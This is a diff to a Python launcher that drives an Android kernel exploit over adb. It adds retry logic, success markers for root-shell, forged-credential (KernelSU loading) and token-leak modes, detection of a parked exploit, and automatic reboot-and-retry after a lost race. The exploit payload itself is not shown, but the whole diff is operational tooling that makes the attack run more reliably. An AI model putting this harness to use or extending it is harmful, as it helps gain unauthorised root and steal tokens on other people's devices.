@@ -242,6 +242,77 @@ def preflight(dev):
     return errs
 
 
+# ------------------------------------------------------------------- retry
+
+SUCCESS_MARKERS = {
+    "root": "ROOT_SHELL_OK",
+    "fake": "KSU_LOADED",
+    "ids": "pairs=",
+    "leak": "token",
+}
+
+
+def device_dirty(dev):
+    """A parked exploit or a live module means the next run cannot be clean."""
+    _, out, _ = dev.sh("pidof timer >/dev/null 2>&1 && echo PARKED; "
+                       "grep -q '^kernelsu ' /proc/modules && echo MODULE")
+    return "PARKED" in out or "MODULE" in out
+
+
+def reboot_and_wait(adb, serial, timeout=240):
+    print("[*] rebooting the device")
+    run([adb, "-s", serial, "reboot"], 60)
+    time.sleep(5)
+    deadline = time.time() + timeout
+    while time.time() < deadline:
+        rc, out, _ = run([adb, "-s", serial, "shell", "getprop sys.boot_completed"], 20)
+        if rc == 0 and out.strip() == "1":
+            time.sleep(5)
+            print("[*] device is back")
+            return True
+        time.sleep(3)
+    return False
+
+
+def run_once(adb, serial, cmd, timeout, marker):
+    """Stream one attempt. Returns (rc, success, parked).
+
+    `fake` always ends parked once KSU_LOADED lands (the forged cred page is
+    deliberately not reaped), so success and parked are separate signals.
+    """
+    proc = subprocess.Popen([adb, "-s", serial, "shell", cmd],
+                            stdout=subprocess.PIPE, stderr=subprocess.STDOUT,
+                            text=True, encoding="utf-8", errors="replace")
+    success = False
+    parked = False
+    deadline = time.time() + timeout
+    try:
+        for line in iter(proc.stdout.readline, ""):
+            sys.stdout.write(line)
+            sys.stdout.flush()
+            if marker and marker in line:
+                success = True
+            low = line.lower()
+            if ("parking without reap" in low or "holding zombie" in low
+                    or "parked" in low):
+                parked = True
+                if success:
+                    print("[+] root is live; parked state is expected "
+                          "(reboot when you are done)")
+                else:
+                    print("[!] exploit parked (race lost)")
+                break
+            if time.time() > deadline:
+                print("[!] client timeout")
+                break
+    finally:
+        try:
+            proc.wait(timeout=5)
+        except subprocess.TimeoutExpired:
+            proc.terminate()
+    return proc.returncode, success, parked
+
+
 # ------------------------------------------------------------------- main
 
 def main():
@@ -259,6 +330,10 @@ def main():
     parser.add_argument("--list", action="store_true")
     parser.add_argument("--dry-run", action="store_true")
     parser.add_argument("--timeout", type=int, default=1800)
+    parser.add_argument("--retry", type=int, default=1,
+                        help="full attempts before giving up (default 1)")
+    parser.add_argument("--reboot-on-fail", action="store_true",
+                        help="reboot and retry when a race is lost")
     args = parser.parse_args()
 
     cands = adb_candidates(args.adb)
@@ -343,33 +418,31 @@ def main():
     cmd = f"sh {REMOTE_SCRIPT} {args.mode}"
     if args.mode == "leak":
         cmd += f" {args.seconds}"
-    print(f"run    : {cmd}")
-    proc = subprocess.Popen([adb, "-s", serial, "shell", cmd],
-                            stdout=subprocess.PIPE, stderr=subprocess.STDOUT,
-                            text=True, encoding="utf-8", errors="replace")
-    parked = False
-    deadline = time.time() + args.timeout
-    try:
-        for line in iter(proc.stdout.readline, ""):
-            sys.stdout.write(line)
-            sys.stdout.flush()
-            low = line.lower()
-            if ("parking without reap" in low or "holding zombie" in low
-                    or "parked" in low):
-                print("[!] exploit parked (race lost) -> reboot the device")
-                parked = True
-                break
-            if time.time() > deadline:
-                print("[!] client timeout")
-                break
-    finally:
-        try:
-            proc.wait(timeout=5)
-        except subprocess.TimeoutExpired:
-            proc.terminate()
-    if parked:
-        return 3
-    return 0 if proc.returncode == 0 else 1
+
+    marker = SUCCESS_MARKERS.get(args.mode)
+    attempts = max(1, args.retry)
+
+    if args.reboot_on_fail and device_dirty(dev):
+        print("[*] device still holds a parked exploit; rebooting first")
+        reboot_and_wait(adb, serial)
+
+    for attempt in range(1, attempts + 1):
+        if attempts > 1:
+            print(f"=== attempt {attempt}/{attempts} ===")
+        print(f"run    : {cmd}")
+        rc, success, parked = run_once(adb, serial, cmd, args.timeout, marker)
+        if success:
+            return 0
+        if attempt == attempts:
+            return 3 if parked else (0 if rc == 0 else 1)
+        if not args.reboot_on_fail:
+            print("[!] attempt failed; rerun manually or pass --reboot-on-fail")
+            return 3 if parked else 1
+        print("[!] attempt failed; rebooting and retrying")
+        if not reboot_and_wait(adb, serial):
+            print("[!] device did not come back", file=sys.stderr)
+            return 5
+    return 1
 
 
 if __name__ == "__main__":
